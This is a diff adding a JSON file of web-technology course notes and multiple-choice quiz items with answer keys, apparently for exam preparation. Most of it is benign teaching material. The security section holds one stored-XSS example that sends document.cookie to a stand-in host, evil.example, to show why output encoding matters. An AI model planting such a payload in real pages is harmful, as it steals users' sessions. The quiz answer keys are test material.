@@ -1,0 +1,1997 @@
+{
+ "course": "WT",
+ "notes": {
+  "WT01": {
+   "oneLine": "The **internet** is a global network of networks; the **World Wide Web** is a service on top of it where **browsers** fetch **resources** identified by **URLs** from **web servers** using **HTTP**.",
+   "points": [
+    "Internet = infrastructure (TCP/IP). Web = documents and apps linked by hyperlinks (Tim Berners-Lee, 1989).",
+    "**URL** parts: `https://portal.example.edu:443/student/marks?term=fall#top` → scheme, host, port, path, **query string**, fragment.",
+    "Loading a page: DNS lookup → TCP (and TLS) connection → HTTP request → response → browser parses HTML, fetches CSS/JS/images → renders.",
+    "**HTTP** is request–response and **stateless**. Methods: **GET** (read; safe, idempotent), **POST** (create/submit), **PUT** (replace; idempotent), **PATCH** (partial update), **DELETE** (idempotent).",
+    "Status codes: **200** OK, **201** Created, **301/302** redirect, **304** Not Modified, **400** Bad Request, **401** Unauthorized (not logged in), **403** Forbidden (no permission), **404** Not Found, **500** Internal Server Error, **503** Service Unavailable.",
+    "Headers: Content-Type, Cache-Control, Set-Cookie, Authorization. **HTTPS** = HTTP over TLS.",
+    "Architectures: client–server, **three-tier** (presentation, application, data), static vs dynamic sites, **SPA**."
+   ],
+   "code": {
+    "lang": "text",
+    "source": "GET /student/marks?term=fall HTTP/1.1\nHost: portal.example.edu\nAccept: text/html\nCookie: session=abc123\n\nHTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8\nCache-Control: no-store\n\n<!DOCTYPE html> ...",
+    "title": "An HTTP request and response"
+   },
+   "table": {
+    "head": [
+     "Code",
+     "Meaning",
+     "Typical cause"
+    ],
+    "rows": [
+     [
+      "200",
+      "OK",
+      "Success"
+     ],
+     [
+      "201",
+      "Created",
+      "A POST created a resource"
+     ],
+     [
+      "301 / 302",
+      "Moved / Found",
+      "Redirect"
+     ],
+     [
+      "401",
+      "Unauthorized",
+      "Not logged in"
+     ],
+     [
+      "403",
+      "Forbidden",
+      "Logged in, but not allowed"
+     ],
+     [
+      "404",
+      "Not Found",
+      "Wrong URL"
+     ],
+     [
+      "500",
+      "Server error",
+      "Bug on the server"
+     ]
+    ]
+   },
+   "trap": "**401** means 'you are not authenticated'; **403** means 'you are authenticated but not allowed'.",
+   "remember": "URL = scheme://host:port/path?query#fragment.",
+   "mistakes": [
+    "Using GET for actions that change data.",
+    "Thinking the internet and the web are the same thing."
+   ],
+   "summary": [
+    "Internet vs web; URLs.",
+    "How a page loads.",
+    "HTTP methods, status codes, headers."
+   ]
+  },
+  "WT02": {
+   "oneLine": "**HTML5** gives a page its **structure and meaning** using **semantic elements**; **CSS3** controls its **presentation** using selectors, the **box model**, layout (Flexbox, Grid) and the **cascade**.",
+   "points": [
+    "Semantic HTML5: `<header>`, `<nav>`, `<main>`, `<section>`, `<article>`, `<aside>`, `<footer>`, `<figure>`. Helps accessibility and SEO.",
+    "Forms: `<form action method>`, input types (email, number, date, password), `required`, `pattern`, `<label for>`. Media: `<audio>`, `<video>`, `<canvas>`.",
+    "Accessibility: `alt` text on images, labels on inputs, headings in order, sufficient colour contrast.",
+    "CSS selectors: element, `.class`, `#id`, descendant `a b`, child `a > b`, attribute, pseudo-classes `:hover`, `:nth-child()`, pseudo-elements `::before`.",
+    "**Specificity**: inline > id > class/attribute/pseudo-class > element. `!important` overrides (avoid). Later rules win ties.",
+    "**Box model**: content + padding + border + margin. `box-sizing: border-box` includes padding and border in the width.",
+    "Layout: **Flexbox** (one dimension), **Grid** (two dimensions), `position` (static, relative, absolute, fixed, sticky). Units: px, %, em, **rem**, vw/vh."
+   ],
+   "code": {
+    "lang": "html",
+    "source": "<main>\n  <article class=\"card\">\n    <h2>NSCT Mock</h2>\n    <p>60 MCQs in 2 hours.</p>\n  </article>\n</main>\n<style>\n  .card { box-sizing: border-box; width: 300px; padding: 20px; border: 2px solid #356bff; }\n  main  { display: grid; grid-template-columns: repeat(auto-fit, minmax(240px, 1fr)); gap: 16px; }\n</style>",
+    "title": "Semantic markup and a responsive grid"
+   },
+   "table": {
+    "head": [
+     "Selector",
+     "Specificity (id, class, element)"
+    ],
+    "rows": [
+     [
+      "p",
+      "(0, 0, 1)"
+     ],
+     [
+      ".note",
+      "(0, 1, 0)"
+     ],
+     [
+      "#main",
+      "(1, 0, 0)"
+     ],
+     [
+      "#main .note p",
+      "(1, 1, 1)"
+     ],
+     [
+      "nav a:hover",
+      "(0, 1, 2)"
+     ]
+    ]
+   },
+   "trap": "With the default `box-sizing: content-box`, `width: 300px; padding: 20px; border: 2px` makes the box **344px** wide; with `border-box` it stays 300px.",
+   "remember": "Flexbox for a row or column; Grid for rows and columns.",
+   "mistakes": [
+    "Using `<div>` for everything instead of semantic elements.",
+    "Fighting specificity with !important."
+   ],
+   "summary": [
+    "Semantic HTML5, forms, accessibility.",
+    "Selectors, specificity, cascade.",
+    "Box model, Flexbox, Grid, units."
+   ]
+  },
+  "WT03": {
+   "oneLine": "**Responsive web design** makes one site work on phones, tablets and desktops, using **fluid layouts**, **flexible images** and **media queries**, often built **mobile first**.",
+   "points": [
+    "The **viewport meta tag** `<meta name=\"viewport\" content=\"width=device-width, initial-scale=1\">` stops phones from zooming out a desktop layout.",
+    "**Fluid grids**: widths in %, fr, or with `minmax()`; avoid fixed pixel widths for containers.",
+    "**Flexible media**: `img { max-width: 100%; height: auto; }`; `srcset` and `<picture>` for different image sizes.",
+    "**Media queries**: `@media (min-width: 768px) { … }`. **Mobile first** = base styles for small screens, then `min-width` queries add layout for larger ones.",
+    "**Breakpoints** follow the content, commonly around 640, 768, 1024, 1280px.",
+    "Relative units (`rem`, `em`, `%`, `vw`) and `clamp()` for fluid typography.",
+    "Frameworks: Bootstrap (12-column grid), Tailwind CSS (utility classes, e.g. `md:grid-cols-2`). Touch targets should be at least about 44 × 44 px.",
+    "Test on real devices and browser dev tools; check for horizontal scrolling."
+   ],
+   "code": {
+    "lang": "css",
+    "source": "/* mobile first: one column */\n.cards { display: grid; grid-template-columns: 1fr; gap: 1rem; }\nimg    { max-width: 100%; height: auto; }\n\n/* tablets and up: two columns */\n@media (min-width: 768px)  { .cards { grid-template-columns: repeat(2, 1fr); } }\n/* desktops: three columns */\n@media (min-width: 1024px) { .cards { grid-template-columns: repeat(3, 1fr); } }\n\nh1 { font-size: clamp(1.5rem, 4vw, 3rem); }",
+    "title": "A mobile-first responsive grid"
+   },
+   "table": {
+    "head": [
+     "Technique",
+     "Purpose"
+    ],
+    "rows": [
+     [
+      "Viewport meta tag",
+      "Use the device width instead of a zoomed-out desktop width"
+     ],
+     [
+      "Fluid grid",
+      "Columns that stretch and wrap"
+     ],
+     [
+      "max-width: 100% on images",
+      "Images never overflow their container"
+     ],
+     [
+      "Media queries",
+      "Change layout at breakpoints"
+     ],
+     [
+      "srcset / <picture>",
+      "Send smaller images to small screens"
+     ]
+    ]
+   },
+   "trap": "Without the **viewport meta tag**, a phone renders the page at about 980px wide and shrinks it, so media queries for small screens never apply.",
+   "remember": "Mobile first: start small, add `min-width` queries for bigger screens.",
+   "mistakes": [
+    "Fixed-width containers (e.g. width: 1200px) that force horizontal scrolling.",
+    "Tiny tap targets on phones."
+   ],
+   "summary": [
+    "Viewport, fluid grids, flexible media.",
+    "Media queries and mobile first.",
+    "Frameworks and testing."
+   ]
+  },
+  "WT04": {
+   "oneLine": "**JavaScript** adds behaviour to web pages. It manipulates the **DOM** (the page's tree of elements), reacts to **events**, and handles **asynchronous** work with **callbacks, promises and async/await**.",
+   "points": [
+    "Variables: `let` and `const` (block scope); avoid `var` (function scope, hoisting surprises).",
+    "Types: number, string, boolean, null, undefined, object, symbol, bigint. `===` compares without type conversion; `==` converts (`'5' == 5` is true).",
+    "Functions: declarations, arrow functions `(a, b) => a + b`; closures keep access to outer variables.",
+    "**DOM**: `document.querySelector()`, `textContent`, `classList.add()`, `createElement`, `appendChild`.",
+    "**Events**: `addEventListener('click', handler)`; events **bubble** up; `event.preventDefault()`; **event delegation** handles many children from one parent listener.",
+    "**Event loop**: JavaScript runs on one thread; async callbacks wait in queues (promises/microtasks before timers).",
+    "**fetch()** returns a promise: `const res = await fetch(url); const data = await res.json();`.",
+    "Never insert untrusted text with `innerHTML` (XSS risk); use `textContent`."
+   ],
+   "code": {
+    "lang": "javascript",
+    "source": "console.log('A');\nsetTimeout(() => console.log('B'), 0);\nPromise.resolve().then(() => console.log('C'));\nconsole.log('D');\n// Output order: A D C B  (sync code, then promise microtasks, then timers)",
+    "title": "The event loop order"
+   },
+   "table": {
+    "head": [
+     "Expression",
+     "Result",
+     "Why"
+    ],
+    "rows": [
+     [
+      "'5' == 5",
+      "true",
+      "== converts types"
+     ],
+     [
+      "'5' === 5",
+      "false",
+      "Different types"
+     ],
+     [
+      "typeof null",
+      "'object'",
+      "A historical quirk"
+     ],
+     [
+      "[] + []",
+      "''",
+      "Both become empty strings"
+     ],
+     [
+      "0.1 + 0.2 === 0.3",
+      "false",
+      "Floating point"
+     ]
+    ]
+   },
+   "trap": "`setTimeout(fn, 0)` does **not** run immediately: it runs after the current code **and** after pending promise callbacks.",
+   "remember": "Use `===`, `const`/`let`, and `textContent` for user data.",
+   "mistakes": [
+    "Using `innerHTML` with user input.",
+    "Forgetting `await`, so a promise object is used instead of its value."
+   ],
+   "summary": [
+    "Variables, types, equality, functions.",
+    "DOM and events.",
+    "Event loop, promises, fetch, async/await."
+   ]
+  },
+  "WT05": {
+   "oneLine": "**Client-side frameworks** such as **React, Angular and Vue** build interactive interfaces from reusable **components**, keeping the UI in sync with **state**. Many apps are **single-page applications (SPAs)**, often with **server-side rendering** for speed and SEO.",
+   "points": [
+    "**Components**: reusable pieces with their own markup, style and logic.",
+    "**Declarative UI**: describe what the UI should look like for a given state; the framework updates the DOM.",
+    "**React**: JSX, **props** (passed in, read-only), **state** (`useState`), effects (`useEffect`), **virtual DOM** diffing; one-way data flow.",
+    "**Angular**: full framework by Google, TypeScript, components + services, dependency injection, two-way binding.",
+    "**Vue**: progressive framework, templates, reactivity, single-file components.",
+    "**SPA**: one HTML page; client-side routing; fast navigation but heavier first load and SEO challenges. **SSR/SSG** (Next.js, Nuxt) render HTML on the server or at build time.",
+    "State management: lifting state up, context, Redux/Pinia. Build tools: npm, Vite, webpack.",
+    "Lists need stable **keys** so the framework updates the right items."
+   ],
+   "code": {
+    "lang": "javascript",
+    "source": "import { useState } from 'react';\n\nfunction Counter({ label }) {              // label is a prop\n  const [count, setCount] = useState(0);   // count is state\n  return (\n    <button onClick={() => setCount(count + 1)}>\n      {label}: {count}\n    </button>\n  );\n}\n// <Counter label=\"Questions answered\" />",
+    "title": "A React component with props and state"
+   },
+   "table": {
+    "head": [
+     "",
+     "React",
+     "Angular",
+     "Vue"
+    ],
+    "rows": [
+     [
+      "Type",
+      "UI library",
+      "Full framework",
+      "Progressive framework"
+     ],
+     [
+      "Language",
+      "JavaScript/JSX (TS optional)",
+      "TypeScript",
+      "JavaScript/TS, templates"
+     ],
+     [
+      "Data binding",
+      "One-way",
+      "Two-way available",
+      "Two-way available (v-model)"
+     ],
+     [
+      "Backed by",
+      "Meta",
+      "Google",
+      "Community"
+     ]
+    ]
+   },
+   "trap": "In React, **props** are read-only inputs from the parent; to change what a component shows, update its **state** (or the parent's).",
+   "remember": "UI = f(state).",
+   "mistakes": [
+    "Changing state directly (count++) instead of using the setter.",
+    "Rendering lists without stable keys."
+   ],
+   "summary": [
+    "Components and declarative UI.",
+    "React, Angular, Vue.",
+    "SPAs, SSR/SSG, state management."
+   ]
+  },
+  "WT06": {
+   "oneLine": "**Server-side programming** handles requests on the server: it runs business logic, talks to databases and returns HTML or JSON. Common platforms are **Node.js** (JavaScript, event-driven) and **PHP**; others include Python, Java and C#.",
+   "points": [
+    "**Node.js**: JavaScript runtime on V8; **single-threaded event loop** with **non-blocking I/O**: good for many concurrent I/O-bound connections; poor for heavy CPU work on the main thread.",
+    "**Express.js**: minimal Node framework: routes (`app.get('/path', handler)`), **middleware** (functions that run in a chain: logging, parsing, auth).",
+    "npm manages packages (`package.json`).",
+    "**PHP**: server-side scripting embedded in HTML; runs per request; superglobals `$_GET`, `$_POST`, `$_SESSION`; frameworks Laravel, Symfony.",
+    "Other stacks: Python (Django, Flask, FastAPI), Java (Spring), C# (ASP.NET Core), Ruby on Rails.",
+    "Server responsibilities: **validate all input** (never trust the client), authenticate and authorise, access data, handle errors, log.",
+    "Rendering: server templates (EJS, Blade, Jinja) or JSON APIs for front-end frameworks."
+   ],
+   "code": {
+    "lang": "javascript",
+    "source": "const express = require('express');\nconst app = express();\napp.use(express.json());                      // middleware: parse JSON bodies\n\napp.get('/api/courses/:code', (req, res) => {\n  const code = req.params.code.toUpperCase();\n  res.json({ code, topics: code === 'DB' ? 13 : 0 });\n});\n\napp.listen(3000);\n// GET /api/courses/db  ->  {\"code\":\"DB\",\"topics\":13}",
+    "title": "A tiny Express API"
+   },
+   "table": {
+    "head": [
+     "",
+     "Node.js",
+     "PHP"
+    ],
+    "rows": [
+     [
+      "Language",
+      "JavaScript",
+      "PHP"
+     ],
+     [
+      "Model",
+      "Long-running process, event loop",
+      "Script runs per request"
+     ],
+     [
+      "Strength",
+      "Real-time apps, many connections",
+      "Easy hosting, CMSs like WordPress"
+     ],
+     [
+      "Frameworks",
+      "Express, NestJS, Next.js",
+      "Laravel, Symfony"
+     ]
+    ]
+   },
+   "trap": "Client-side validation improves the user experience but gives **no security**: the server must **validate everything again**.",
+   "remember": "Middleware runs in order: each can modify the request, respond, or call next().",
+   "mistakes": [
+    "Running CPU-heavy loops on Node's main thread (blocks all requests).",
+    "Trusting values like role or price sent from the browser."
+   ],
+   "summary": [
+    "Role of server-side code.",
+    "Node.js, Express, middleware.",
+    "PHP and other stacks; validation."
+   ]
+  },
+  "WT07": {
+   "oneLine": "A **REST API** exposes **resources** at URLs and uses **HTTP methods** to act on them, usually exchanging **JSON**. REST is **stateless**, cacheable and uses a uniform interface.",
+   "points": [
+    "Resources are nouns: `/students`, `/students/42`, `/students/42/marks`. Methods are verbs.",
+    "CRUD mapping: **POST** create, **GET** read, **PUT/PATCH** update, **DELETE** delete.",
+    "Constraints: client–server, **stateless** (each request carries all it needs, e.g. a token), cacheable, uniform interface, layered system.",
+    "Status codes: 200 OK, **201 Created** (with a Location header), **204 No Content**, 400, 401, 403, 404, 409 Conflict, 422, 500.",
+    "**JSON**: `{\"name\": \"Hira\", \"cgpa\": 3.71, \"courses\": [\"DB\", \"AI\"]}`. Keys in double quotes.",
+    "Good practice: plural nouns, versioning (`/v1/`), pagination (`?page=2&limit=20`), filtering, clear errors, **HTTPS**, **authentication** (tokens such as JWT, API keys), rate limiting.",
+    "Alternatives: **GraphQL** (client asks for exact fields), gRPC, SOAP (XML, older). **CORS** controls which websites' scripts may call an API from the browser."
+   ],
+   "code": {
+    "lang": "text",
+    "source": "GET    /api/v1/students?section=CS-5A&page=1   -> 200 [ {...}, {...} ]\nGET    /api/v1/students/42                     -> 200 {\"id\":42,\"name\":\"Hira\"}\nPOST   /api/v1/students        {\"name\":\"Zara\"} -> 201 Location: /api/v1/students/43\nPATCH  /api/v1/students/43     {\"name\":\"Zara A.\"} -> 200\nDELETE /api/v1/students/43                     -> 204 No Content",
+    "title": "RESTful routes"
+   },
+   "table": {
+    "head": [
+     "Action",
+     "Method + URL",
+     "Success code"
+    ],
+    "rows": [
+     [
+      "List",
+      "GET /courses",
+      "200"
+     ],
+     [
+      "Read one",
+      "GET /courses/DB",
+      "200"
+     ],
+     [
+      "Create",
+      "POST /courses",
+      "201"
+     ],
+     [
+      "Replace",
+      "PUT /courses/DB",
+      "200 / 204"
+     ],
+     [
+      "Partial update",
+      "PATCH /courses/DB",
+      "200"
+     ],
+     [
+      "Delete",
+      "DELETE /courses/DB",
+      "204"
+     ]
+    ]
+   },
+   "trap": "REST URLs should name **resources (nouns)**; `/getStudent?id=4` or `/deleteCourse` puts the verb in the URL instead of using the HTTP method.",
+   "remember": "Nouns in the URL, verbs in the method.",
+   "mistakes": [
+    "Returning 200 with an error message in the body instead of a proper status code.",
+    "Storing session state on the server for a supposedly stateless API without need."
+   ],
+   "summary": [
+    "Resources, methods, CRUD mapping.",
+    "REST constraints and status codes.",
+    "JSON, versioning, pagination, auth, alternatives."
+   ]
+  },
+  "WT08": {
+   "oneLine": "Web applications store data in **databases**. Server code connects through **drivers**, **connection pools** and often an **ORM**, using **parameterised queries** to stay safe from SQL injection.",
+   "points": [
+    "**Relational** databases (MySQL, PostgreSQL, SQL Server) use SQL and tables; **NoSQL** (MongoDB documents, Redis key–value, Cassandra wide-column) trade schema rigidity for flexibility or scale.",
+    "Connecting: driver (e.g. `pg`, `mysql2`, PDO in PHP), a **connection string**, credentials kept in **environment variables**, not in code.",
+    "**Connection pooling** reuses open connections instead of opening one per request.",
+    "**Parameterised queries / prepared statements** separate SQL from data: the only reliable fix for SQL injection.",
+    "**ORMs** (Prisma, Sequelize, Eloquent, Django ORM, Hibernate) map tables to objects; beware the **N + 1 query problem**.",
+    "**Transactions** keep related changes atomic (BEGIN … COMMIT / ROLLBACK).",
+    "**Migrations** version the schema; **indexes** speed up lookups; caching (Redis) reduces database load.",
+    "Backend-as-a-service (Supabase, Firebase) adds APIs and row-level security on top of a database."
+   ],
+   "code": {
+    "lang": "php",
+    "source": "<?php\n$pdo = new PDO(getenv('DB_DSN'), getenv('DB_USER'), getenv('DB_PASS'));\n$stmt = $pdo->prepare('SELECT name, cgpa FROM students WHERE reg_no = ?');\n$stmt->execute([$_GET['reg']]);          // value sent separately from the SQL\n$student = $stmt->fetch(PDO::FETCH_ASSOC);\necho htmlspecialchars($student['name'] ?? 'Not found');",
+    "title": "A prepared statement with PDO"
+   },
+   "table": {
+    "head": [
+     "",
+     "SQL (relational)",
+     "NoSQL (e.g. document)"
+    ],
+    "rows": [
+     [
+      "Schema",
+      "Fixed tables and columns",
+      "Flexible documents"
+     ],
+     [
+      "Relationships",
+      "Joins, foreign keys",
+      "Embedding or references"
+     ],
+     [
+      "Transactions",
+      "Strong ACID",
+      "Varies by product"
+     ],
+     [
+      "Scaling",
+      "Mostly vertical (plus replicas)",
+      "Often horizontal sharding"
+     ]
+    ]
+   },
+   "trap": "The **N + 1 problem**: loading 100 courses then running one query per course for its topics makes **101 queries**; fetch them in one join or a batched query.",
+   "remember": "Credentials in environment variables; values in parameters.",
+   "mistakes": [
+    "Building SQL by concatenating user input.",
+    "Opening a new database connection for every request without a pool."
+   ],
+   "summary": [
+    "SQL vs NoSQL.",
+    "Drivers, pools, ORMs, transactions.",
+    "Parameterised queries, migrations, indexes, caching."
+   ]
+  },
+  "WT09": {
+   "oneLine": "Because HTTP is stateless, web apps keep users logged in with **sessions** (server-side, identified by a **cookie**) or **tokens** such as **JWT**. **Authentication** proves who you are; **authorisation** decides what you may do.",
+   "points": [
+    "**Cookies**: small data the browser sends back with each request. Attributes: **HttpOnly** (no JavaScript access), **Secure** (HTTPS only), **SameSite** (CSRF protection), Expires/Max-Age, Domain, Path.",
+    "**Session-based auth**: after login, the server stores session data and gives the browser a random session ID cookie.",
+    "**Token-based auth (JWT)**: a signed token (header.payload.signature, base64url) holding claims like user id and expiry; the server verifies the signature. JWTs are signed, **not encrypted**: do not put secrets in them.",
+    "Store passwords as **slow salted hashes** (bcrypt, Argon2). Add **rate limiting/lockout**, **MFA**, secure password reset by email link with expiry.",
+    "**OAuth 2.0** lets users grant an app limited access to another service; **OpenID Connect** adds login ('Sign in with Google'). **SSO** shares one login across apps.",
+    "**Authorisation**: role-based (student, teacher, admin) and ownership checks, always on the **server**.",
+    "Log out by destroying the session / revoking tokens; regenerate the session ID after login (prevents session fixation)."
+   ],
+   "code": {
+    "lang": "text",
+    "source": "Set-Cookie: session=7f3a9c...; HttpOnly; Secure; SameSite=Lax; Path=/; Max-Age=3600\n\nJWT = base64url(header) . base64url(payload) . signature\npayload: {\"sub\": \"S-014\", \"role\": \"student\", \"exp\": 1798000000}\nAnyone can decode the payload; only the server's key can produce a valid signature.",
+    "title": "A secure session cookie and a JWT"
+   },
+   "table": {
+    "head": [
+     "",
+     "Server sessions",
+     "JWT tokens"
+    ],
+    "rows": [
+     [
+      "State stored",
+      "On the server",
+      "In the token (client)"
+     ],
+     [
+      "Revoking",
+      "Easy: delete the session",
+      "Harder: short expiry or a deny list"
+     ],
+     [
+      "Scaling",
+      "Needs shared session store",
+      "Stateless servers"
+     ],
+     [
+      "Typical use",
+      "Traditional web apps",
+      "APIs, mobile apps"
+     ]
+    ]
+   },
+   "trap": "A JWT's payload is only **base64url-encoded**, not encrypted: anyone holding the token can read it.",
+   "remember": "Authentication = who you are. Authorisation = what you may do.",
+   "mistakes": [
+    "Storing tokens where JavaScript can read them when XSS is possible.",
+    "Checking roles only in the front end."
+   ],
+   "summary": [
+    "Cookies and their security attributes.",
+    "Sessions vs JWT.",
+    "Password storage, MFA, OAuth/OIDC, authorisation."
+   ]
+  },
+  "WT10": {
+   "oneLine": "**Web security** protects apps from common attacks listed in the **OWASP Top 10**, such as **injection**, **XSS**, **CSRF**, **broken access control** and misconfiguration. Defence relies on validating input, encoding output, least privilege and secure defaults.",
+   "points": [
+    "**SQL injection**: fix with parameterised queries.",
+    "**Cross-site scripting (XSS)**: attacker script runs in other users' browsers. Types: stored, reflected, DOM-based. Fix: **output encoding/escaping**, avoid `innerHTML` with untrusted data, **Content-Security-Policy**, HttpOnly cookies.",
+    "**CSRF**: a malicious site makes the victim's browser send an authenticated request. Fix: **CSRF tokens**, **SameSite cookies**, re-authentication for sensitive actions.",
+    "**Broken access control** (OWASP #1 in 2021): e.g. changing `/marks/41` to `/marks/42` shows another student's data (**IDOR**). Fix: server-side checks on every request, row-level security.",
+    "Others: security misconfiguration, vulnerable dependencies, cryptographic failures, SSRF, logging failures.",
+    "Headers: **HTTPS + HSTS**, CSP, X-Content-Type-Options, frame-ancestors (clickjacking).",
+    "File uploads: check type and size, rename, store outside the web root, serve with short-lived signed links."
+   ],
+   "code": {
+    "lang": "html",
+    "source": "<!-- A stored XSS payload someone types into a comment box -->\n<script>fetch('https://evil.example/steal?c=' + document.cookie)</script>\n\n<!-- Safe output: escaped, so it shows as text instead of running -->\n&lt;script&gt;fetch(...)&lt;/script&gt;",
+    "title": "XSS and output encoding"
+   },
+   "table": {
+    "head": [
+     "Attack",
+     "What happens",
+     "Main defence"
+    ],
+    "rows": [
+     [
+      "SQL injection",
+      "Input runs as SQL",
+      "Parameterised queries"
+     ],
+     [
+      "XSS",
+      "Attacker script runs in victims' browsers",
+      "Output encoding, CSP"
+     ],
+     [
+      "CSRF",
+      "Forged requests using the victim's cookies",
+      "CSRF tokens, SameSite cookies"
+     ],
+     [
+      "IDOR / broken access control",
+      "Reading others' records by changing IDs",
+      "Server-side authorisation checks"
+     ],
+     [
+      "Clickjacking",
+      "Page framed and tricked clicks",
+      "frame-ancestors / X-Frame-Options"
+     ]
+    ]
+   },
+   "trap": "Hiding a button in the UI is **not** access control: an attacker can send the request directly, so the **server** must check permissions.",
+   "remember": "Validate input, encode output, check permissions on the server.",
+   "mistakes": [
+    "Blacklisting a few characters instead of encoding output.",
+    "Using sequential IDs without ownership checks."
+   ],
+   "summary": [
+    "OWASP Top 10 overview.",
+    "SQLi, XSS, CSRF, IDOR.",
+    "Security headers and safe file uploads."
+   ]
+  },
+  "WT11": {
+   "oneLine": "**Deployment** puts a web app online for users: choose **hosting**, configure **domains, DNS and HTTPS**, automate builds with **CI/CD**, and monitor the running site.",
+   "points": [
+    "Hosting types: **shared hosting** (cheap, PHP sites), **VPS** (your own virtual server), **cloud IaaS** (AWS, Azure, GCP), **PaaS** (Heroku-style, Render), **static/JAMstack hosts and serverless** (Vercel, Netlify, GitHub Pages).",
+    "**Domain + DNS**: register a domain; point it with **A/AAAA** (IP) or **CNAME** (alias) records.",
+    "**HTTPS**: TLS certificates (free from Let's Encrypt); redirect HTTP to HTTPS.",
+    "**Web servers / reverse proxies**: Nginx, Apache; they serve static files, terminate TLS and forward to app servers.",
+    "**CI/CD**: on every push, run tests and build automatically (GitHub Actions); deploy to staging, then production; **preview deployments** for branches.",
+    "**Environment variables** for secrets and settings per environment (dev, staging, production), never committed.",
+    "**Containers** (Docker) package the app with its dependencies; orchestration with Kubernetes.",
+    "Performance: **CDN**, caching headers, compression (gzip/Brotli), image optimisation. Operations: logging, monitoring, uptime alerts, backups, **rollback**."
+   ],
+   "code": {
+    "lang": "yaml",
+    "source": "# .github/workflows/deploy.yml  (simplified)\nname: build-and-test\non: [push]\njobs:\n  ci:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - uses: actions/setup-node@v4\n        with: { node-version: 20 }\n      - run: npm ci\n      - run: npm test\n      - run: npm run build",
+    "title": "A CI workflow that tests every push"
+   },
+   "table": {
+    "head": [
+     "Hosting",
+     "You manage",
+     "Good for"
+    ],
+    "rows": [
+     [
+      "Shared hosting",
+      "Files only",
+      "Small PHP sites"
+     ],
+     [
+      "VPS / IaaS",
+      "OS, server, app",
+      "Full control"
+     ],
+     [
+      "PaaS",
+      "App code and config",
+      "Fast deployment of apps"
+     ],
+     [
+      "Static / serverless (Vercel, Netlify, Pages)",
+      "Code; platform builds and scales",
+      "Front ends, JAMstack, Next.js"
+     ]
+    ]
+   },
+   "trap": "Never commit `.env` files with secrets; set environment variables in the hosting platform instead.",
+   "remember": "Push → test → build → deploy → monitor (and be able to roll back).",
+   "mistakes": [
+    "Deploying straight to production without tests or staging.",
+    "Forgetting to renew certificates or redirect HTTP to HTTPS."
+   ],
+   "summary": [
+    "Hosting options.",
+    "Domains, DNS, HTTPS, reverse proxies.",
+    "CI/CD, environment variables, containers, CDNs, monitoring."
+   ]
+  }
+ },
+ "questions": [
+  {
+   "id": "WT01-01",
+   "topic": "WT01",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which HTTP status code means the resource was not found?",
+   "o": [
+    "404",
+    "200",
+    "500",
+    "301"
+   ],
+   "a": "A",
+   "why": "4xx are client errors."
+  },
+  {
+   "id": "WT01-02",
+   "topic": "WT01",
+   "d": 1,
+   "skill": "understand",
+   "q": "In the URL https://site.pk/search?q=nsct, what is `q=nsct`?",
+   "o": [
+    "The path",
+    "The query string",
+    "The fragment",
+    "The port"
+   ],
+   "a": "B",
+   "why": "Parameters after ?."
+  },
+  {
+   "id": "WT01-03",
+   "topic": "WT01",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which HTTP method should be used to submit a new form entry that creates a record?",
+   "o": [
+    "GET",
+    "POST",
+    "HEAD",
+    "OPTIONS"
+   ],
+   "a": "B",
+   "why": "POST creates or submits data."
+  },
+  {
+   "id": "WT01-04",
+   "topic": "WT01",
+   "d": 2,
+   "skill": "apply",
+   "q": "A logged-in student opens an admin page and the server refuses. Which status code fits best?",
+   "o": [
+    "401",
+    "403",
+    "404",
+    "500"
+   ],
+   "a": "B",
+   "why": "Authenticated but not allowed."
+  },
+  {
+   "id": "WT01-05",
+   "topic": "WT01",
+   "d": 2,
+   "skill": "analyze",
+   "q": "Which methods are idempotent (repeating them has the same effect as once)?",
+   "o": [
+    "POST only",
+    "POST and PATCH",
+    "GET, PUT and DELETE",
+    "None"
+   ],
+   "a": "C",
+   "why": "POST may create duplicates."
+  },
+  {
+   "id": "WT01-06",
+   "topic": "WT01",
+   "d": 2,
+   "skill": "understand",
+   "q": "What does it mean that HTTP is stateless?",
+   "o": [
+    "It cannot send data",
+    "It has no headers",
+    "It only uses UDP",
+    "Each request is independent; the server does not remember earlier requests by itself"
+   ],
+   "a": "D",
+   "why": "Cookies or tokens add state."
+  },
+  {
+   "id": "WT01-07",
+   "topic": "WT01",
+   "d": 3,
+   "skill": "analyze",
+   "q": "In a three-tier web architecture, which tier holds the business rules?",
+   "o": [
+    "Presentation tier",
+    "Data tier",
+    "Application (logic) tier",
+    "Network tier"
+   ],
+   "a": "C",
+   "why": "Between the UI and the database."
+  },
+  {
+   "id": "WT01-08",
+   "topic": "WT01",
+   "d": 3,
+   "skill": "evaluate",
+   "q": "A browser gets 304 Not Modified for a stylesheet. What happens?",
+   "o": [
+    "The server sends the file again",
+    "An error page appears",
+    "The browser uses its cached copy",
+    "The file is deleted"
+   ],
+   "a": "C",
+   "why": "Saves bandwidth."
+  },
+  {
+   "id": "WT02-01",
+   "topic": "WT02",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which HTML5 element is meant for the main navigation links?",
+   "o": [
+    "<aside>",
+    "<nav>",
+    "<section>",
+    "<div>"
+   ],
+   "a": "B",
+   "why": "Semantic elements describe their role."
+  },
+  {
+   "id": "WT02-02",
+   "topic": "WT02",
+   "d": 1,
+   "skill": "understand",
+   "q": "Which CSS property makes width include padding and border?",
+   "o": [
+    "display: block",
+    "position: absolute",
+    "overflow: hidden",
+    "box-sizing: border-box"
+   ],
+   "a": "D",
+   "why": "Border-box sizing."
+  },
+  {
+   "id": "WT02-03",
+   "topic": "WT02",
+   "d": 2,
+   "skill": "apply",
+   "q": "With content-box sizing, `width: 200px; padding: 10px; border: 5px` gives what total width?",
+   "o": [
+    "230px",
+    "215px",
+    "220px",
+    "200px"
+   ],
+   "a": "A",
+   "why": "200 + 2×10 + 2×5 = 230."
+  },
+  {
+   "id": "WT02-04",
+   "topic": "WT02",
+   "d": 2,
+   "skill": "apply",
+   "q": "Which selector has the highest specificity?",
+   "o": [
+    ".menu a",
+    "#header .logo",
+    "nav ul li a",
+    "div p"
+   ],
+   "a": "B",
+   "why": "It contains an id."
+  },
+  {
+   "id": "WT02-05",
+   "topic": "WT02",
+   "d": 2,
+   "skill": "understand",
+   "q": "Which layout system is designed for two-dimensional layouts of rows and columns?",
+   "o": [
+    "Inline-block",
+    "Flexbox",
+    "CSS Grid",
+    "Floats"
+   ],
